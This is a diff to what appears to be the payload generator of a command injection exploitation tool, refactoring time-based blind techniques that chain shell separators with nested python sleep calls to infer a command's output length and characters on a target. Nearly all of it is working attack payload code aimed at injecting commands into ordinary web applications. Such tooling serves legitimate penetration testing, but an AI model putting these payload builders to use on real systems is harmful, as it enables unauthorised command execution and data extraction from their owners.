@@ -200,6 +200,11 @@ def _timed_comparison(timesec, expected, length_expr, comparison="=="):
   return ("sleep $((" + str(timesec) + "*(" + str(expected) + comparison + length_expr + ")))")
 
 # The same, delayed by the alternative interpreter rather than by 'sleep'.
+# A pipe chains the comparison with one of its own, as the pipeline it replaces did: a test as the last
+# command of a pipeline answers true on ksh93 whatever it compared, so the comparison is made in the delay.
+def _timed_lead(separator):
+  return "|" if separator in ("|", "||") else separator
+
 def _py_timed_comparison(timesec, expected, length_expr, comparison="=="):
   delay = "time.sleep($((" + str(timesec) + "*(" + str(expected) + comparison + length_expr + "))))"
   return (settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c " +
@@ -306,16 +311,9 @@ def decision_alter_interpreter(separator, TAG, output_length, timesec, http_requ
                  settings.RANDOM_VAR_GENERATOR + "1=" + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"print(len(\'" + TAG + "\'))\"" + settings.CMD_SUB_SUFFIX + separator +
                  settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep($((" + str(timesec) + "*(" + str(output_length) + "==${" + settings.RANDOM_VAR_GENERATOR + "1}))))\"" + settings.CMD_SUB_SUFFIX
                  )
-    elif separator in ("&", "&&") and checks.substitution_nests():
-      payload = separator + _py_timed_comparison(timesec, output_length,
+    elif separator in ("&", "&&", "|", "||") and checks.substitution_nests():
+      payload = _timed_lead(separator) + _py_timed_comparison(timesec, output_length,
                   settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"print(len('" + TAG + "'))\"" + settings.CMD_SUB_SUFFIX)
-    elif separator in ("|", "||") and checks.substitution_nests():
-      pipe = "|"
-      payload = (pipe +
-                 # Find the length of the output, using readline().
-                 "[ " + str(output_length) + " -ne " + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"print(len(\'" + TAG + "\'))\") ] " + "||" +
-                 settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(0)\") " + pipe + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(" + str(timesec) + settings.CMD_SUB_SUFFIX + "\"" + settings.CMD_SUB_SUFFIX
-                 )
     else:
       pass
 
@@ -466,15 +464,8 @@ def cmd_execution_alter_interpreter(separator, cmd, output_length, timesec, http
                  settings.RANDOM_VAR_GENERATOR + "1=" + _py_length_expr(cmd) + separator +
                  settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep($((" + str(timesec) + "*(" + str(output_length) + "==${" + settings.RANDOM_VAR_GENERATOR + "1}))))\"" + settings.CMD_SUB_SUFFIX
                  )
-    elif separator in ("&", "&&") and checks.substitution_nests():
-      payload = separator + _py_timed_comparison(timesec, output_length, _py_length_expr(cmd))
-    elif separator in ("|", "||") and checks.substitution_nests():
-      pipe = "|"
-      payload = (pipe +
-                 # Find the length of the output, using readline().
-                 "[ " + str(output_length) + " -ne " + _py_length_expr(cmd) + " ] " + "||" +
-                 settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(0)\") " + pipe + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(" + str(timesec) + settings.CMD_SUB_SUFFIX + "\"" + settings.CMD_SUB_SUFFIX
-                 )
+    elif separator in ("&", "&&", "|", "||") and checks.substitution_nests():
+      payload = _timed_lead(separator) + _py_timed_comparison(timesec, output_length, _py_length_expr(cmd))
     else:
       pass
 
@@ -490,7 +481,7 @@ def get_length(separator, cmd, candidate_length, timesec, http_request_method):
   if settings.TARGET_OS == settings.OS.WINDOWS:
     chain = checks.windows_separator(separator)
     if chain is not None:
-      payload = checks.windows_probe(chain, cmd, "GEQ", candidate_length, timesec)
+      payload = checks.windows_length_probe(chain, cmd, candidate_length, timesec)
 
   else:
     settings.USER_APPLIED_CMD = cmd
@@ -556,14 +547,8 @@ def get_length_alter_interpreter(separator, cmd, candidate_length, timesec, http
                  settings.RANDOM_VAR_GENERATOR + "1=" + _py_length_expr(cmd) + separator +
                  settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep($((" + str(timesec) + "*(" + str(candidate_length) + "<=${" + settings.RANDOM_VAR_GENERATOR + "1}))))\"" + settings.CMD_SUB_SUFFIX
                  )
-    elif separator in ("&", "&&") and checks.substitution_nests():
-      payload = separator + _py_timed_comparison(timesec, candidate_length, _py_length_expr(cmd), "<=")
-    elif separator in ("|", "||") and checks.substitution_nests():
-      pipe = "|"
-      payload = (pipe +
-                 "[ " + str(candidate_length) + " -gt " + _py_length_expr(cmd) + " ] " + "||" +
-                 settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(0)\") " + pipe + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(" + str(timesec) + settings.CMD_SUB_SUFFIX + "\"" + settings.CMD_SUB_SUFFIX
-                 )
+    elif separator in ("&", "&&", "|", "||") and checks.substitution_nests():
+      payload = _timed_lead(separator) + _py_timed_comparison(timesec, candidate_length, _py_length_expr(cmd), "<=")
     else:
       pass
 
@@ -711,7 +696,6 @@ __Warning__: The alternative shells are still experimental.
 def get_char_alter_interpreter(separator, cmd, num_of_chars, ascii_char, timesec, http_request_method, operator="-le"):
   payload = ""
   win_operator = "GEQ" if operator == "-le" else "EQU"
-  inverted_operator = "-gt" if operator == "-le" else "-ne"
   arith_operator = "<=" if operator == "-le" else "=="
   if settings.TARGET_OS == settings.OS.WINDOWS:
     chain = checks.windows_separator(separator)
@@ -727,15 +711,9 @@ def get_char_alter_interpreter(separator, cmd, num_of_chars, ascii_char, timesec
                  settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep($((" + str(timesec) + "*(" + str(ascii_char) + arith_operator + "${" + settings.RANDOM_VAR_GENERATOR + "}))))\"" + settings.CMD_SUB_SUFFIX
                  )
 
-    elif separator in ("&", "&&") and checks.substitution_nests():
-      payload = separator + _py_timed_comparison(timesec, ascii_char,
+    elif separator in ("&", "&&", "|", "||") and checks.substitution_nests():
+      payload = _timed_lead(separator) + _py_timed_comparison(timesec, ascii_char,
                   _py_ordinal_expr(cmd, num_of_chars), arith_operator)
-    elif separator in ("|", "||") and checks.substitution_nests():
-      pipe = "|"
-      payload = (pipe +
-                 "[ " + str(ascii_char) + settings.SINGLE_WHITESPACE + inverted_operator + settings.SINGLE_WHITESPACE + _py_ordinal_expr(cmd, num_of_chars) + " ] " + "||" +
-                 settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(0)\") " + pipe + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(" + str(timesec) + settings.CMD_SUB_SUFFIX + "\"" + settings.CMD_SUB_SUFFIX
-                 )
 
     else:
       pass
@@ -763,15 +741,9 @@ def fp_result_alter_interpreter(separator, cmd, num_of_chars, ascii_char, timese
                  settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep($((" + str(timesec) + "*(" + str(ascii_char) + "==${" + settings.RANDOM_VAR_GENERATOR + "}))))\"" + settings.CMD_SUB_SUFFIX
                  )
 
-    elif separator in ("&", "&&") and checks.substitution_nests():
-      payload = separator + _py_timed_comparison(timesec, ascii_char,
+    elif separator in ("&", "&&", "|", "||") and checks.substitution_nests():
+      payload = _timed_lead(separator) + _py_timed_comparison(timesec, ascii_char,
                   settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"print(" + settings.CMD_SUB_PREFIX + "echo " + settings.CMD_SUB_PREFIX + cmd + ")))\r\"" + settings.CMD_SUB_SUFFIX)
-    elif separator in ("|", "||") and checks.substitution_nests():
-      pipe = "|"
-      payload = (pipe +
-                 "[ " + str(ascii_char) + " -ne " + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"print(" + settings.CMD_SUB_PREFIX + "echo " + settings.CMD_SUB_PREFIX + cmd + ")))\r\") ] " + "||" +
-                 settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(0)\") " + pipe + settings.CMD_SUB_PREFIX + settings.LINUX_PYTHON_INTERPRETER + " -c \"import time\rtime.sleep(" + str(timesec) + settings.CMD_SUB_SUFFIX + "\"" + settings.CMD_SUB_SUFFIX
-                 )
     else:
       pass
 
